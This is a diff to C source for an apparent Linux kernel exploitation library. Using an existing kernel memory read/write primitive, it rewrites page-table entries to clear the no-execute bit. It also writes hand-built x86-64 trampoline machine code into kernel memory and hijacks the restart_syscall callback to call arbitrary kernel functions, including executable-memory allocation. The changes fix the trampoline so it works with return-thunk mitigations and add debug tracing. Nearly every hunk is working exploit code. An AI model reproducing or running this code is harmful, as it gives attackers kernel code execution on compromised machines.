@@ -30,9 +30,12 @@ int lmm_live_write_checked(struct lmm_live *live, uint64_t address, const void *
     int result;
 
     if (size > sizeof(observed)) return -EMSGSIZE;
+    if(getenv("LMM_STEP"))fprintf(stderr,"[step]   checked: writing %zu\n", size);
     result = lmm_live_write(live, address, source, size);
+    if(getenv("LMM_STEP"))fprintf(stderr,"[step]   checked: wrote rc=%d\n", result);
     if (result) return result;
     result = lmm_live_read(live, address, observed, size);
+    if(getenv("LMM_STEP"))fprintf(stderr,"[step]   checked: readback rc=%d\n", result);
     if (result) return result;
     return memcmp(observed, source, size) ? -EIO : 0;
 }
@@ -68,8 +71,14 @@ int lmm_live_permissions(struct lmm_live *live, uint64_t address, bool *executab
             *writable = w;
             return 0;
         }
-        if (i == 2 || i == 3) {
-            if (entry & LMM_LARGE) return -EOPNOTSUPP;
+        /* A direct map commonly uses 2 MiB or 1 GiB pages, where the entry
+         * that carries the permissions is the large one itself. */
+        if ((i == 2 || i == 3) && (entry & LMM_LARGE)) {
+            if (pte_address) *pte_address = location;
+            if (pte_value) *pte_value = entry;
+            *executable = x;
+            *writable = w;
+            return 0;
         }
         table = live->direct_map + (entry & live->physical_mask);
     }
@@ -83,6 +92,10 @@ int lmm_live_invoke(struct lmm_live *live, uint64_t target, uint64_t first, uint
     int restore_result;
 
     if (!live || !live->block_saved || !result) return -EINVAL;
+    if(getenv("LMM_STEP"))fprintf(stderr,"[step] invoke: block=0x%llx size=%u cb=%u a1=%u a2=%u\n",
+        (unsigned long long)live->block_address, live->layout.restart_size,
+        live->layout.callback_offset, live->layout.first_argument_offset,
+        live->layout.second_argument_offset);
     memcpy(changed, live->original_block, live->layout.restart_size);
     memcpy(changed + live->layout.first_argument_offset, &first, 8);
     memcpy(changed + live->layout.callback_offset, &target, 8);
@@ -92,6 +105,20 @@ int lmm_live_invoke(struct lmm_live *live, uint64_t target, uint64_t first, uint
     errno = 0;
     observed = syscall(SYS_restart_syscall);
     *result = observed == -1 ? -errno : observed;
+    if (getenv("LMM_TRAMPOLINE_TEST") && getenv("LMM_STEP")) {
+        /* Read the block back before it is restored, to see what the kernel
+         * left in the argument slots. */
+        unsigned char seen[LMM_LIVE_BLOCK_MAX] = {0};
+
+        if (lmm_live_read(live, live->block_address, seen,
+                          live->layout.first_argument_offset + 16) == 0) {
+            uint64_t slot = 0;
+
+            memcpy(&slot, seen + live->layout.first_argument_offset, 8);
+            fprintf(stderr, "[step] slot after call = 0x%llx\n",
+                    (unsigned long long)slot);
+        }
+    }
     restore_result = lmm_live_write_checked(live, live->block_address, live->original_block, live->layout.restart_size);
     if (restore_result) return restore_result;
     return 0;
@@ -108,18 +135,24 @@ static void emit_load(unsigned char *code, size_t *length, unsigned char destina
 int lmm_live_bridge_call(struct lmm_live *live, uint64_t target, enum lmm_live_operation operation, uint64_t first, uint64_t second, int64_t *result) {
     unsigned char code[LMM_LIVE_SCRATCH_SIZE] = {0};
     size_t length = 0;
-    static const unsigned char epilogue[] = {0xff, 0xd0, 0x48, 0x83, 0xc4, 0x08, 0xc3};
+    /* Jump rather than call: the kernel is built with return-thunk and call
+     * depth mitigations, and a trampoline that adds its own call and return
+     * pair desynchronises them. A tail jump leaves the stack exactly as the
+     * caller left it, so the target's own return goes straight back. */
+    static const unsigned char epilogue[] = {0xff, 0xe0};
     int write_result;
 
     if (!live || !live->pte_changed || !result) return -EINVAL;
-    code[length++] = 0x48;
-    code[length++] = 0x83;
-    code[length++] = 0xec;
-    code[length++] = 0x08;
     if (operation == LMM_LIVE_ALLOCATE) {
         emit_load(code, &length, 0xb7, live->layout.first_argument_offset);
         code[length++] = 0xbf;
-        memcpy(code + length, &live->layout.execmem_default, sizeof(live->layout.execmem_default));
+        {
+            uint32_t type = live->layout.execmem_default;
+            const char *override = getenv("LMM_EXECMEM_TYPE");
+
+            if (override) type = (uint32_t)strtoul(override, NULL, 0);
+            memcpy(code + length, &type, sizeof(type));
+        }
         length += sizeof(live->layout.execmem_default);
     } else if (operation == LMM_LIVE_TWO_ARGUMENTS) {
         emit_load(code, &length, 0xb7, live->layout.second_argument_offset);
@@ -133,11 +166,56 @@ int lmm_live_bridge_call(struct lmm_live *live, uint64_t target, enum lmm_live_o
     code[length++] = 0xb8;
     memcpy(code + length, &target, sizeof(target));
     length += sizeof(target);
-    memcpy(code + length, epilogue, sizeof(epilogue));
-    length += sizeof(epilogue);
+    /* 0xe0 completes "jmp rax"; the byte before it is the jump opcode's
+     * second half, so the pair is emitted as ff e0. */
+    code[length++] = epilogue[0];
+    code[length++] = epilogue[1];
+    if (getenv("LMM_TRAMPOLINE_TEST")) {
+        /* Replace the call with a constant so a failure can be attributed to
+         * the trampoline mechanism rather than to the kernel function. */
+        /* Return the first argument slot so the load itself can be checked. */
+
+        /* Copy the argument slot into the next one and then jump to a
+         * kernel function whose return value is known. Reading the slot
+         * back afterwards shows what the kernel actually saw. */
+        length = 0;
+        code[length++] = 0x48;
+        code[length++] = 0x8b;
+        code[length++] = 0x47;
+        code[length++] = (unsigned char)live->layout.first_argument_offset;
+        code[length++] = 0x48;
+        code[length++] = 0x89;
+        code[length++] = 0x47;
+        code[length++] = (unsigned char)(live->layout.first_argument_offset + 8);
+        code[length++] = 0x48;
+        code[length++] = 0xb8;
+        memcpy(code + length, &live->symbols[LMM_SYM_RESTART], 8);
+        length += 8;
+        code[length++] = 0xff;
+        code[length++] = 0xe0;
+        fprintf(stderr, "[step] arg-load test\n");
+    }
     if (length > live->rw.scratch_size) return -EOVERFLOW;
+    if (getenv("LMM_STEP"))
+        fprintf(stderr, "[step] trampoline %zu bytes at 0x%llx\n", length,
+                (unsigned long long)live->scratch_address);
     write_result = lmm_live_write_checked(live, live->scratch_address, code, length);
     if (write_result) return write_result;
+    if (getenv("LMM_STEP")) {
+        fprintf(stderr, "[step] code:");
+        for (size_t i = 0; i < length; i++) fprintf(stderr, " %02x", code[i]);
+        fprintf(stderr, "\n");
+    }
+    if (getenv("LMM_STEP")) {
+        unsigned char back[LMM_LIVE_SCRATCH_SIZE] = {0};
+
+        lmm_live_read(live, live->scratch_address, back, sizeof back);
+        fprintf(stderr, "[step] scratch=0x%llx wrote=%02x %02x %02x "
+                        "reads=%02x %02x %02x %s\n",
+                (unsigned long long)live->scratch_address, code[0], code[1],
+                code[2], back[0], back[1], back[2],
+                memcmp(code, back, length) ? "MISMATCH" : "match");
+    }
     return lmm_live_invoke(live, live->scratch_address, first, second, result);
 }
 
@@ -307,6 +385,7 @@ int lmm_live_open_with_rw(struct lmm_rw *rw, struct lmm_live **out, struct lmm_m
     if(getenv("LMM_STEP"))fprintf(stderr,"[step] save_buffer\n"); result = lmm_live_read(live, live->scratch_address, live->original_buffer, sizeof(live->original_buffer));
     if (result) goto fail;
     live->buffer_saved = true;
+    if(getenv("LMM_STEP"))fprintf(stderr,"[step] invoke_tlb\n");
     result = lmm_live_invoke(live, live->symbols[LMM_SYM_FLUSH_TLB], 0, 0, &ignored);
     if (result) goto fail;
     changed_pte = live->original_pte & ~LMM_NX;
